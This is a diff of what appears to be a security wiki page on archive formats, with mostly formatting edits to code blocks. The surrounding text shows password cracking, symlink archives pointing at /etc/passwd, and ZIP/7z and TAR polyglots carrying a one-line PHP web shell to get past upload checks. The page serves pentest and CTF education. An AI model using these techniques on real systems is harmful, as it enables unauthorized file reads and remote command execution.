@@ -11,7 +11,7 @@ description: Different kinds of file archives, like ZIP, RAR or TAR
 Sometimes a zip file can be corrupted, either intentionally or unintentionally. You can try to fix it using the `-FF` flag in `zip`:
 
 ```shell-session
-$ zip -FF archive.zip --out fixed.zip
+zip -FF archive.zip --out fixed.zip
 ```
 
 Sometimes `binwalk` can also help with finding files in the ZIP when `unzip` cannot. You may find compressed files. Specifically for [DEFLATE](https://en.wikipedia.org/wiki/Deflate), the following tool can help visualize how data is encoded and could help find more hidden facts about it:
@@ -29,7 +29,7 @@ Most types of archive files can set a password that encrypts the content until t
 I spent a lot of time automating the cracking of password-protected archives in my [default](https://github.com/JorianWoltjer/default) tool:
 
 ```shell-session
-$ default crack archive.zip
+default crack archive.zip
 ```
 
 It will automatically recognize the type of encryption used and start hashcat or john to crack it using a wordlist.&#x20;
@@ -40,7 +40,7 @@ Doing it manually would require you to first get a hash using a tool like `zip2j
 
 An interesting little thing about most archive file formats is the fact that when they are encrypted, you can still read the filenames and structure, only the content is encrypted. This can already give a good idea of what kind of files the archive contains.&#x20;
 
-<pre class="language-shell-session"><code class="lang-shell-session"><strong>$ unzip -v archive.zip
+<pre class="language-shellscript"><code class="lang-shellscript"><strong>$ unzip -v archive.zip
 </strong>Archive:  archive.zip
  Length   Method    Size  Cmpr    Date    Time   CRC-32   Name
 --------  ------  ------- ---- ---------- ----- --------  ----
@@ -121,7 +121,7 @@ Processes afterward might read/write to this file but accidentally **follow the 
 
 When using `zip` to include a symlink you made, it will by default **follow the symlink** and include the content of the file it is pointing to. This may be useful for [linux-privilege-escalation](../linux/linux-privilege-escalation/ "mention") when an application zips a symlink you make locally, but in a scenario where it only _extracts_ the file, you should keep the symlink intact inside the ZIP file using the `--symlinks` option:
 
-<pre class="language-shell-session"><code class="lang-shell-session"><strong>$ ln -s /etc/passwd link        # Create symlink locally
+<pre class="language-shellscript"><code class="lang-shellscript"><strong>$ ln -s /etc/passwd link        # Create symlink locally
 </strong><strong>$ zip --symlinks payload.zip *  # Add to new archive
 </strong>$ unzip -p link.zip link        # View to confirm symlink was added
 /etc/passwd
@@ -134,7 +134,7 @@ Attributes = _ lrwxrwxrwx
 
 By default, the `tar` command will allow storing and extracting symlinks:
 
-<pre class="language-shell-session"><code class="lang-shell-session"><strong>$ ln -s /etc/passwd link  # Create symlink locally
+<pre class="language-shellscript"><code class="lang-shellscript"><strong>$ ln -s /etc/passwd link  # Create symlink locally
 </strong><strong>$ tar -cvf payload.tar *  # Add to new archive
 </strong>$ tar -tvf payload.tar    # View to confirm symlink was added
 lrwxrwxrwx user/user     0 2023-00-00 00:00 link -> /etc/passwd
@@ -154,7 +154,7 @@ When some code tries to validate a ZIP file before extracting it, there is a hig
 
 A useful tool that can help us with this is [`truepolyglot`](https://github.com/ansemjo/truepolyglot) which has a `zipany` mode that can prefix a ZIP file with any content, and fix the offsets so it unzips without any errors. When we prefix a regular ZIP file with a 7z file, it will result in a special polyglot file that is a valid ZIP with some content, but `7z x` extracts it with the .7z's content. This confusion may bypass some checks.
 
-<pre class="language-shell-session"><code class="lang-shell-session">$ echo dummy > file.txt
+<pre class="language-shellscript"><code class="lang-shellscript">$ echo dummy > file.txt
 <strong>$ zip file.zip file.txt  # Prepare ZIP (carrier)
 </strong>
 $ echo '&#x3C;?php system($_GET["cmd"]) ?>' > shell.php
@@ -166,7 +166,7 @@ $ echo '&#x3C;?php system($_GET["cmd"]) ?>' > shell.php
 
 This created a `polyglot.zip` file which has the properties described above, confusing ZIP parsers thinking it is an innocent file, but has different contents when extracting using `7z x`:
 
-<pre class="language-shell-session"><code class="lang-shell-session"><strong>$ unzip -l polyglot.zip  # Shows only file.txt
+<pre class="language-shellscript"><code class="lang-shellscript"><strong>$ unzip -l polyglot.zip  # Shows only file.txt
 </strong>  Length      Date    Time    Name
 ---------  ---------- -----   ----
         8  2023-10-18 20:52   file.txt
@@ -199,7 +199,7 @@ In the previous trick, we learned that [ZIP](https://github.com/corkami/pics/blo
 
 To solve this, [TAR ](https://github.com/corkami/pics/blob/master/binary/TAR.png)can be used which does not require magic bytes at the start of the file like ZIP. When you try to create a raw `.tar` file using `tar -cf`, you may notice that it immediately starts with the filename you added:
 
-<pre class="language-shell-session"><code class="lang-shell-session">$ touch ABCDEFGH
+<pre class="language-shellscript"><code class="lang-shellscript">$ touch ABCDEFGH
 <strong>$ tar -cf test.tar ABCDEFGH
 </strong><strong>$ hd test.tar 
 </strong>00000000  41 42 43 44 45 46 47 48  00 00 00 00 00 00 00 00  |ABCDEFGH........|
@@ -209,7 +209,7 @@ To solve this, [TAR ](https://github.com/corkami/pics/blob/master/binary/TAR.png
 
 This can be abused to overwrite this filename with the ZIP magic bytes, which will happily be parsed as a filename. By overwriting these bytes, we bypass the magic bytes at the start of the file, and during extraction, the rest of the files in the TAR will be extracted.&#x20;
 
-<pre class="language-shell-session"><code class="lang-shell-session">$ echo 'dummy' > file.txt
+<pre class="language-shellscript"><code class="lang-shellscript">$ echo 'dummy' > file.txt
 $ zip file.zip file.txt  # Prepare ZIP (carrier)
 
 $ echo '&#x3C;?php system($_GET["cmd"]) ?>' > shell.php
@@ -222,7 +222,7 @@ $ touch $'PK\x03\x04'
 
 The `shell.tar` file will have the correct magic bytes already, which are kept after the `truepolyglot` in the final `polyglot.zip` file. This will have ZIP magic bytes, be a valid parsable ZIP file, and at the same time be recognized as TAR by `7z`. See the following demo:
 
-<pre class="language-shell-session"><code class="lang-shell-session"><strong>$ head -c 4 polyglot.zip | hd  # Correct magic bytes
+<pre class="language-shellscript"><code class="lang-shellscript"><strong>$ head -c 4 polyglot.zip | hd  # Correct magic bytes
 </strong>00000000  50 4b 03 04           |PK..|
 00000004
 <strong>$ unzip -l polyglot.zip  # Shows only file.txt
